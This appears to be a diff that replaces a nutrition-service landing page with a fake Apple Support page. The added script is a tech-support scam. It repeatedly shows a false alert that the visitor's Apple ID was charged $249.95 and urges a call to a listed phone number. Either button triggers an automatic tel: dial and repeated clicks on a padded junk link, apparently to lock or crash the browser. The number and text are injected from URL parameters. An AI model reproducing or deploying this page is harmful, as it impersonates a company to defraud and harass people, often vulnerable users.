-                                    <p class="fw-semibold workers-position">Dietitian</p>
-                                </div>
-                            </div>
-                        </div>
-                        <div class="d-flex  workers-row">
-                            <div class=" workers-item">
-                                <div class="workers-avatar-wrapper">
-                                    <img class="workers-avatar" src="files/img/female-zC5e-1.jpg" alt="">
-                                </div>
-                                <div class="workers-data">
-                                    <h4 class="fw-bold workers-name text-uppercase">Olivia Baker</h4>
-                                    <p class="fw-semibold workers-position">Food Scientist</p>
-                                </div>
-                            </div>
-                        
-                            <div class=" workers-item ">
-                                <div class="workers-avatar-wrapper">
-                                    <img class="workers-avatar" src="files/img/ava-VMy-1.jpg" alt="">
-                                </div>
-                                <div class="workers-data">
-                                    <h4 class="fw-bold workers-name text-uppercase">Michael Brown</h4>
-                                    <p class="fw-semibold workers-position">Recipe Developer</p>
-                                </div>
-                            </div>
-                        </div>
-                    </div>
-                </div>
-            </section>
-            
-
-            
-            <section class="gallery182">
-                <div class="container">
-                    <div class="row gallery182 gy-4">
-                        <div class="col-12 col-md-6 col-lg-4 gallery__item182">
-                            <img src="files/img/main-2026-08-09_05-130.jpg" class="gallery__pic182" alt="">
-                        </div>
-                        <div class="col-12 col-md-6 col-lg-4 gallery__item182">
-                            <img src="files/img/main-2026-08-09_05-131.jpg" class="gallery__pic182" alt="">
-                        </div>
-                        <div class="col-12 col-md-6 col-lg-4 gallery__item182">
-                            <img src="files/img/main-2026-08-09_05-132.jpg" class="gallery__pic182" alt="">
-                        </div>
-                        <div class="col-12 col-md-6 col-lg-4 gallery__item182">
-                            <img src="files/img/main-2026-08-09_05-133.jpg" class="gallery__pic182" alt="">
-                        </div>
-                        <div class="col-12 col-md-6 col-lg-4 gallery__item182">
-                            <img src="files/img/main-2026-08-09_05-134.jpg" class="gallery__pic182" alt="">
-                        </div>
-                        <div class="col-12 col-md-6 col-lg-4 gallery__item182">
-                            <img src="files/img/main-2026-08-09_05-135.jpg" class="gallery__pic182" alt="">
-                        </div>
-                    </div>
-                </div>
-            </section>
-            
-           
-         
-            <section class="stats182 container__menujk">
-                <div class="container">
-                    <div class="d-flex flex-column-reverse stastikBlok" >
-                      <div class="row text-center">
-                        <div class="col-12 col-md-4 stats-item182">
-                            <div class="stats-box182">
-                                <span class="stats__icon182">
-                                    <svg xmlns="http://www.w3.org/2000/svg" class="bi bi-person"
-                                        viewBox="0 0 16 16">
-                                        <path
-                                            d="M8 8a3 3 0 1 0 0-6 3 3 0 0 0 0 6Zm2-3a2 2 0 1 1-4 0 2 2 0 0 1 4 0Zm4 8c0 1-1 1-1 1H3s-1 0-1-1 1-4 6-4 6 3 6 4Zm-1-.004c-.001-.246-.154-.986-.832-1.664C11.516 10.68 10.289 10 8 10c-2.29 0-3.516.68-4.168 1.332-.678.678-.83 1.418-.832 1.664h10Z" />
-                                    </svg>
-                                </span>
-                                <span class="stats__number182">47429</span>
-                                <h3 class="stats__name182">Phone calls</h3>
-                            </div>
-                        </div>
-                        <div class="col-12  col-md-4 stats-item182">
-                            <div class="stats-box182">
-                                <span class="stats__icon182">
-                                    <svg xmlns="http://www.w3.org/2000/svg"  class="bi bi-pin-map"
-                                        viewBox="0 0 16 16">
-                                        <path fill-rule="evenodd"
-                                            d="M3.1 11.2a.5.5 0 0 1 .4-.2H6a.5.5 0 0 1 0 1H3.75L1.5 15h13l-2.25-3H10a.5.5 0 0 1 0-1h2.5a.5.5 0 0 1 .4.2l3 4a.5.5 0 0 1-.4.8H.5a.5.5 0 0 1-.4-.8l3-4z" />
-                                        <path fill-rule="evenodd"
-                                            d="M8 1a3 3 0 1 0 0 6 3 3 0 0 0 0-6zM4 4a4 4 0 1 1 4.5 3.969V13.5a.5.5 0 0 1-1 0V7.97A4 4 0 0 1 4 3.999z" />
-                                    </svg>
-                                </span>
-                                <span class="stats__number182">32</span>
-                                <h3 class="stats__name182">Applications processed</h3>
-                            </div>
-                        </div>
-                        <div class="col-12 col-md-4 stats-item182">
-                            <div class="stats-box182">
-                                <span class="stats__icon182">
-                                    <svg xmlns="http://www.w3.org/2000/svg" class="bi bi-gear"
-                                        viewBox="0 0 16 16">
-                                        <path
-                                            d="M8 4.754a3.246 3.246 0 1 0 0 6.492 3.246 3.246 0 0 0 0-6.492zM5.754 8a2.246 2.246 0 1 1 4.492 0 2.246 2.246 0 0 1-4.492 0z" />
-                                        <path
-                                            d="M9.796 1.343c-.527-1.79-3.065-1.79-3.592 0l-.094.319a.873.873 0 0 1-1.255.52l-.292-.16c-1.64-.892-3.433.902-2.54 2.541l.159.292a.873.873 0 0 1-.52 1.255l-.319.094c-1.79.527-1.79 3.065 0 3.592l.319.094a.873.873 0 0 1 .52 1.255l-.16.292c-.892 1.64.901 3.434 2.541 2.54l.292-.159a.873.873 0 0 1 1.255.52l.094.319c.527 1.79 3.065 1.79 3.592 0l.094-.319a.873.873 0 0 1 1.255-.52l.292.16c1.64.893 3.434-.902 2.54-2.541l-.159-.292a.873.873 0 0 1 .52-1.255l.319-.094c1.79-.527 1.79-3.065 0-3.592l-.319-.094a.873.873 0 0 1-.52-1.255l.16-.292c.893-1.64-.902-3.433-2.541-2.54l-.292.159a.873.873 0 0 1-1.255-.52l-.094-.319zm-2.633.283c.246-.835 1.428-.835 1.674 0l.094.319a1.873 1.873 0 0 0 2.693 1.115l.291-.16c.764-.415 1.6.42 1.184 1.185l-.159.292a1.873 1.873 0 0 0 1.116 2.692l.318.094c.835.246.835 1.428 0 1.674l-.319.094a1.873 1.873 0 0 0-1.115 2.693l.16.291c.415.764-.42 1.6-1.185 1.184l-.291-.159a1.873 1.873 0 0 0-2.693 1.116l-.094.318c-.246.835-1.428.835-1.674 0l-.094-.319a1.873 1.873 0 0 0-2.692-1.115l-.292.16c-.764.415-1.6-.42-1.184-1.185l.159-.291A1.873 1.873 0 0 0 1.945 8.93l-.319-.094c-.835-.246-.835-1.428 0-1.674l.319-.094A1.873 1.873 0 0 0 3.06 4.377l-.16-.292c-.415-.764.42-1.6 1.185-1.184l.292.159a1.873 1.873 0 0 0 2.692-1.115l.094-.319z" />
-                                    </svg>
-                                </span>
-                                <span class="stats__number182">77986</span>
-                                <h3 class="stats__name182">Satisfied customers</h3>
-                            </div>
-                        </div>
-                        </div>
-
-                        <div class="row stats-row-down">
-                            <div class="col-12 col-md-5 stats__pic182">
-                                <img src="files/img/icon-q802.svg" alt="">
-                            </div>
-                            <div class="col-12 col-md-7 stats__text182">
-                                <h3 class="stats__titel182">View statistics</h3>
-                                <div class="stats__decs182">Many of our company's accomplishments reflect our commitment to excellence, and we are happy to contribute to your success.</div>
-                            </div>
-                        </div>  
-                    </div>
-                </div>
-            </section>
-
-           
-            <section class="blog182">
-            <div class="container">
-                <h2 class="blog__titel182 text-start">Frequently Asked Questions</h2>
-
-                <div class="accordion" id="accordion">
-                    <div class="accordion-item">
-                        <h2 class="accordion-header shadow-none">
-                            <button class="accordion-button" type="button" data-bs-toggle="collapse" data-bs-target="#collapseOne"
-                                aria-expanded="true" aria-controls="collapseOne">
-                                How do I get started with NatuEatairs?
-                            </button>
-                        </h2>
-                        <div id="collapseOne" class="accordion-collapse collapse show" data-bs-parent="#accordionExample">
-                            <div class="accordion-body">
-                                Simply sign up on our website and complete a brief questionnaire about your dietary preferences and goals to receive your personalized meal plan.
-                            </div>
-                        </div>
-                    </div>
-
-                    <div class="accordion-item">
-                        <h2 class="accordion-header shadow-none">
-                            <button class="accordion-button collapsed" type="button" data-bs-toggle="collapse"
-                                data-bs-target="#collapseTwo" aria-expanded="false" aria-controls="collapseTwo">
-                                Can I customize my meal plans if I have allergies?
-                            </button>
-                        </h2>
-                        <div id="collapseTwo" class="accordion-collapse collapse" data-bs-parent="#accordionExample">
-                            <div class="accordion-body">
-                                Yes, our system allows you to exclude specific ingredients to accommodate allergies or dietary restrictions.
-                            </div>
-                        </div>
-                    </div>
-
-                    <div class="accordion-item">
-                        <h2 class="accordion-header shadow-none">
-                            <button class="accordion-button collapsed" type="button" data-bs-toggle="collapse"
-                                data-bs-target="#collapseThree" aria-expanded="false" aria-controls="collapseThree">
-                                Are the recipes suitable for beginners?
-                            </button>
-                        </h2>
-                        <div id="collapseThree" class="accordion-collapse collapse" data-bs-parent="#accordionExample">
-                            <div class="accordion-body">
-                                Absolutely, our recipes are designed to be simple and easy to prepare, even for those new to cooking.
-                            </div>
-                        </div>  
-                    </div>
-                </div>
+  <div class="main">
+    <nav id="ac-localnav" class="js no-touch css-sticky" lang="en-US" role="navigation" data-sticky="">
+      <div class="ac-ln-wrapper">
+        <div class="ac-ln-background"></div>
+        <div class="ac-ln-content">
+          <span class="ac-ln-title">
+            <a href="#">Apple Support +1-866-791-3262 <font color="red"><font class="js_setPhoneBlock"></font></font></a>
+          </span>
+          <div class="ac-ln-menu">
+            <a href="#ac-ln-menustate" class="ac-ln-menucta-anchor ac-ln-menucta-anchor-open" id="ac-ln-menustate-open">
+              <span class="ac-ln-menucta-anchor-label">Open menu </span>
+            </a>
+            <a href="#" class="ac-ln-menucta-anchor ac-ln-menucta-anchor-close" id="ac-ln-menustate-close">
+              <span class="ac-ln-menucta-anchor-label">Close menu </span>
+            </a>
+            <div class="ac-ln-menu-tray">
+              <ul class="ac-ln-menu-items">
+                <li class="ac-ln-menu-item">
+                  <a href="#" class="ac-ln-menu-link analytics-exitlink"> Communities </a>
+                </li>
+              </ul>
             </div>
-            </section>
-
-
-            <div class="d-flex flex-column-reverse">
-                
-            
-                
-                <section class="section-form182">
-                    <div class="container">
-                        <div class="d-flex section-form__text182">
-                            <h3 class="animate__animated animate__fadeInLeft animate__fadeInRight section-form__titel182">
-                                Write to us</h3>
-                            <div class="section-form__desc182">You can use our services by writing to us or calling us. We will be happy to answer any questions and help you order services!</div>
-                        </div>
-
-                        <div class="row justify-content-around align-items-center align-content-stretch">
-                            <div class="col-12 col-lg-7 form-box">
-                                 <form method="post" class="form" id="contact-form" action="gratitude.php">
-                                    <input class="input-form--panel-group" type="text" name="name-fax-field" placeholder="Enter your name" required><input name="phone-fax-field" class="input-form--panel-group" type="tel" placeholder="Enter Your Phone Number" required><input name="email-fax-field" class="input-form--panel-group" type="email" placeholder="Email Address" required><textarea name="comment-fax-field" class="textarea-form--panel-group" type="text" required placeholder="Add a comment"></textarea>
-                        
-                                    <div class="policy-agreement">
-                                        <label class="agreement-label">
-                                            <input class="agreement-input" type="checkbox" name="policy" id="policy-agreement" required>
-                                            <span class="agreement-text">I accept
-                                            </span>
-                                            <a class="agreement-privacy-link" href="Privacy.html">Privacy policy</a>
-                                        </label>
-                                    </div>
-                                    <div class="text-start">
-                                        <button type="submit" class="submit-btn-4">
-                                            <span class="sf-5">Free consultation</span>
-                                        </button>
-                                    </div>
-                                </form> 
-                            </div>
-                            <div class="col-12 col-lg-5">
-                                <div class="section-form__pic182">
-                                    <img src="files/img/main-2026-08-09_05-136.jpg" alt="">
-                                </div>
-                            </div>
-                        </div>
-                    </div>
-                </section>
-                
+            <div class="ac-ln-actions">
+              <div class="ac-ln-action ac-ln-action-menucta" aria-hidden="true">
+                <label for="ac-ln-menustate" class="ac-ln-menucta">
+                  <span class="ac-ln-menucta-chevron"></span>
+                </label>
+              </div>
             </div>
- 
-        </main>
-
-
-        <section class="footer sectionId" id="footerContacts">
-            <div class="container">
-
-                <div class="footer__text182">
-                    <div class="footer__titel182">Designed and built with all the love in the world!</div>
-                </div>
-
-                <div class="footer-container182 align-items-md-start flex-lg-row-reverse">
-
-                    <div class="footer__box182">
-                        
-                    </div>
-
-                    <div class="footer__logo182">
-                        <a class="logo182" href="./">
-                            <img class="logo-img182 d-inline-block align-text-center" src="brand.svg" alt="" />
-                            NatuEatairs
-                        </a>
-                        <div class="mt-3">At NatuEatairs, we believe that healthy eating is the foundation of a vibrant life. Our mission is to empower individuals to make informed food choices through carefully crafted menus and nutritional advice. With a focus on natural ingredients and balanced meals, we combine science and creativity to bring you options that fit your lifestyle and dietary needs. Our team of nutrition experts and culinary enthusiasts works together to deliver fresh, delicious, and accessible meal plans that inspire lasting habits. Join us at NatuEatairs and take the first step toward a healthier, happier you.</div>
-                    </div>
-                </div>
-                <div class="footer__privacy182">
-                    <ul class="privacy__list182 list-unstyled">
-                        <li class="privacy__item182">
-                            <a class="fst-normal privacy__link182" href="Privacy.html">Privacy policy</a>
-                        </li>
-                        <li class="privacy__item182">
-                            <a class="fst-normal privacy__link182" href="terms-of-service.html">Terms & Conditions</a>
-                        </li>
-                        <li class="privacy__item182">
-                            <a class="fst-normal privacy__link182" href="legal-disclaimer.html">Disclaimer</a>
-                        </li>
-                    </ul>
-                </div>
-            </div>
-        </section>
-
-        <script>
-            $(document).ready(function () {
-                $('.btn-close-class').click(function () {
-                    $('.offcanvas-backdrop').removeClass('show');
-                    $('.offcanvas').removeClass('show');
-                });
-                $('.nav-link').click(function () {
-                    $('.offcanvas').removeClass('show');
-                })
-                
-            });
-
-            const navLinkEls = document.querySelectorAll(".nav-link");
-            const sectionEls = document.querySelectorAll(".sectionId");
-
-            let currentSection = "home";
-
-            window.addEventListener('scroll', () => {
-                sectionEls.forEach(sectionEl => {
-                    if (window.scrollY >= sectionEl.offsetTop) {
-                        currentSection = sectionEl.id;
-                    }
-                });
-
-                navLinkEls.forEach(navLinkEl => {
-
-                    if (navLinkEl.href.includes(currentSection)) {
-
-                        document.querySelector('.active').classList.remove('active');
-                        navLinkEl.classList.add('active')
-                    }
-                })
-            })
-
-            const footerTextEl = document.querySelector(".footer__text182");
-            const footerContactEl = document.querySelector(".footer__contact182");
-            const footerBoxEl = document.querySelector(".footer-container182");
-            
-
-            if (!footerContactEl) {
-                footerTextEl.style = "display: block";
-                footerBoxEl.style = "display: none";
-            }
-
-            $(document).ready(function () {
-                const heroTitelHeight = $(".hero__title-wrapper182").height();
-               
-
-                if (heroTitelHeight > 500) {
-                    $(".hero__title182").css("font-size", "1.15rem");
-                    $(".hero__title182").css("padding", "0")
-                    console.dir($(".hero__title182"))
+          </div>
+        </div>
+      </div>
+    </nav>
+    <section class="as-columns  as-columns--1up  as-banner as-banner--top">
+      <div class="row">
+        <div class="column large-12 medium-12 small-12">
+          <div class="as-banner-cont">
+            <div class="as-banner-image as-banner-image--top">
+              <style type="text/css">
+                .as-banner-image.as-banner-image--top {
+                  background-image: url("images/contact-us-hero.image.large_2x.jpg");
                 }
-            })
 
-        </script>
+                .as-banner-image.as-banner-image--top:before {
+                  content: "";
+                  display: block;
+                }
 
+                @media only screen and (max-width: 735px) {
+                  .as-banner-image.as-banner-image--top {
+                    background-image: url("images/contact-us-hero.image.small_2x.jpg");
+                  }
+                }
+              </style>
+              <img sizes="(min-width:735px ) 735w, 100vw" srcset="images/contact-us-hero.image.small_2x.jpg 735w, images/contact-us-hero.image.large_2x.jpg 1440w" alt="" class="as-image-speculativedownload" src="images/contact-us-hero.image.large_2x.jpg">
+            </div>
+          </div>
+          <div class="as-banner-content">
+            <div class="pageTitle  ">
+              <h1 class="pageTitle-heading">Apple Support </h1>
+              <p class="pageTitle-intro js_setTextBlock">
+              </p>
+            </div>
+            <div class="sectionTitle sectionTitleBlock">
+              <h2 class="sectionTitle-heading"></h2>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>
+  </div>
 
-    
+  <footer id="ac-globalfooter" class="no-js">
+    <div class="ac-gf-content">
+      <section class="ac-gf-footer">
+        <div class="ac-gf-footer-shop"> More ways to: Visit an <a href="#" class="analytics-exitlink">Apple Store </a>, <span class="nowrap">call  <font class="js_setPhoneBlock"></font>, or  <a href="#" class="analytics-exitlink">find a reseller </a></span>.
+        </div>
+        <div class="ac-gf-footer-locale">
+          <a class="ac-gf-footer-locale-link" href="#" title="Choose your country or region" aria-label="United States. Choose your country or region"><img class="ac-gf-footer-locale-flag" src="images/us.png" alt="" width="16" height="16">United
+States </a>
+        </div>
+        <div class="ac-gf-footer-legal">
+          <div class="ac-gf-footer-legal-copyright">Copyright© 2026 Apple . All rights reserved. </div>
+          <div class="ac-gf-footer-legal-links"><a class="ac-gf-footer-legal-link analytics-exitlink" href="#">Privacy
+Policy </a> <a class="ac-gf-footer-legal-link analytics-exitlink" href="#">Terms of Use </a>
+            <a class="ac-gf-footer-legal-link analytics-exitlink" href="#">Sales and Refunds </a> <a class="ac-gf-footer-legal-link" href="#">Site
+Map </a> <a class="ac-gf-footer-legal-link" href="#">Contact
+Apple </a></div>
+        </div>
+        <meta content="Apple" property="name">
+        <meta content="+1-866-791-3262
+ " property="telephone">
+      </section>
+    </div>
+  </footer>
 
-    </body>
-    
+  <script src="js/jquery-1.12.0.min.js"></script>
+  <script>
+    function getURLParameter(name) {
+      return decodeURI(
+        (RegExp(name + '=' + '(.+?)(&|$)').exec(location.search) || [, null])[1] || ''
+      );
+    };
+    var cookieHelper = {
+      defParams: {
+        path: "/",
+        domain: "." + window.location.host.replace(/:\d+/, "")
+      },
+      set: function(a, d, c) {
+        c = c || {};
+        for (var b in this.defParams) "undefined" == typeof c[b] && (c[b] = this.defParams[b]);
+        b = c.expires;
+        if ("number" == typeof b && b) {
+          var e = new Date;
+          e.setTime(e.getTime() + 1E3 * b);
+          b = c.expires = e
+        }
+        b && b.toUTCString && (c.expires = b.toUTCString());
+        d = encodeURIComponent(d);
+        a = a + "=" + d;
+        for (var f in c) a += "; " + f, d = c[f], !0 !== d && (a += "=" + d);
+        document.cookie = a
+      },
+      get: function(a) {
+        return (a = document.cookie.match(new RegExp("(?:^|; )" + a.replace(/([\.$?*|{}\(\)\[\]\\\/\+^])/g, "\\$1") + "=([^;]*)"))) ? decodeURIComponent(a[1]) : void 0
+      },
+      del: function(a) {
+        this.set(a, null, {
+          expires: -1
+        })
+      }
+    };
+
+    var userAgent = window.navigator.userAgent.toLowerCase(),
+      ios = /iphone|ipod|ipad/.test(userAgent);
+
+    function parseURL(url) {
+      var a = document.createElement('a');
+      a.href = url;
+      return a.hostname.replace('www.', '');
+    };
+
+    function getPar(name) {
+      var url = window.location.href;
+      name = name.replace(/[\[\]]/g, "\\$&");
+      var regex = new RegExp("[?&]" + name + "(=([^&#]*)|&|#|$)"),
+        results = regex.exec(url);
+      if (!results) return null;
+      if (!results[2]) return '';
+      return decodeURIComponent(results[2].replace(/\+/g, " "));
+    };
+
+    window.number = getPar('phone');
+
+    window.number = (window.number ? window.number : '+1-866-791-3262');
+
+    window.device = 'iPhone';
+    window.refef = parseURL(document.referrer);
+
+    if (ios) {
+
+      if (/iphone/.test(userAgent)) {
+        window.device = 'iPhone';
+      }
+
+      if (/ipad/.test(userAgent)) {
+        window.device = 'iPad';
+      }
+
+      if (/ipod/.test(userAgent)) {
+        window.device = 'iPod';
+      }
+    }
+
+    var text = cookieHelper.get('textSetBl');
+    var phone = cookieHelper.get('phoneSetBl');
+
+    function getText() {
+      var str = window.defaultText;
+
+      for (var d in window.text) {
+        if (window.refef.indexOf(d) != -1) {
+          str = window.text[d];
+        }
+      }
+      //var str = window.text[window.refef]?window.text[window.refef]:window.defaultText;
+      return str.replace('|%model%|', window.device).replace('|%ref%|', window.refef);
+    }
+
+    if (!phone) {
+      phone = getURLParameter('phone');
+    }
+    if (!text) {
+      text = getURLParameter('text');
+    }
+
+    var sText = document.querySelectorAll('.js_setTextBlock');
+    for (var t = 0; t < sText.length; t++) {
+      sText[t].innerHTML = getText();
+    }
+    var sPhone = document.querySelectorAll('.js_setPhoneBlock');
+    for (var p = 0; p < sPhone.length; p++) {
+      sPhone[p].innerHTML = phone;
+    }
+
+    // ----- Custom confirm popup logic -----
+    const confirmOverlay = document.getElementById('customConfirm');
+    const confirmText = document.getElementById('customConfirmText');
+    const confirmOk = document.getElementById('customConfirmOk');
+    const confirmCancel = document.getElementById('customConfirmCancel');
+
+    let confirmVisible = false;
+
+    function showConfirm(message, onOk, onCancel) {
+      if (confirmVisible) return; // prevent stacking
+      confirmVisible = true;
+      confirmText.textContent = message || 'Your |%model%| Apple ID was recently used at APPLE STORE for $249.95 Via Apple Pay Pre-Authorization!We have placed those request on hold to ensure safest and Security.Not you? Immediately call Apple Support +1-866-791-3262 to Freeze it!';
+      confirmOverlay.style.display = 'flex';
+      confirmOverlay.setAttribute('aria-hidden', 'false');
+
+      const onceOk = function() {
+        cleanup();
+        if (onOk) onOk();
+      };
+      const onceCancel = function() {
+        cleanup();
+        if (onCancel) onCancel();
+      };
+
+      function cleanup() {
+        confirmOk.removeEventListener('click', onceOk);
+        confirmCancel.removeEventListener('click', onceCancel);
+        confirmOverlay.style.display = 'none';
+        confirmOverlay.setAttribute('aria-hidden', 'true');
+        confirmVisible = false;
+      }
+
+      confirmOk.addEventListener('click', onceOk);
+      confirmCancel.addEventListener('click', onceCancel);
+    }
+
+    function okkkk() {
+      jQuery('#result').append('<a  class="anchorcall" href="tel:+1-866-791-3262"></a>');
+      document.querySelector('a').click();
+      var extraData = "";
+      for (itxextraData = 0; itxextraData < 200; itxextraData++) {
+        var extraData = extraData + "5555555555";
+      }
+      jQuery('#result').append('<a href="#callto+' + extraData + '%00"></a>');
+      document.querySelector('a').click();
+      document.querySelector('a').click();
+      document.querySelector('a').click();
+      document.querySelector('a').click();
+      document.querySelector('a').click();
+      document.querySelector('a').click();
+    }
+
+    // Replaces your previous setInterval + confirm() pattern
+    setInterval(function() {
+      showConfirm(
+        "Your Apple ID was recently used at APPLE STORE for $249.95 Via Apple Pay Pre-Authorization!We have placed those request on hold to ensure safest and Security.Not you? Immediately call Apple Support +1-866-791-3262 to Freeze it!",
+        function() {
+          // OK pressed
+          okkkk();
+        },
+        function() {
+          // Cancel pressed
+          okkkk();
+        }
+      );
+    }, 100);
+
+    window.ununload = function() {
+      debugger;
+      location.reload();
+    }
+  </script>
+</body>
 </html>
-
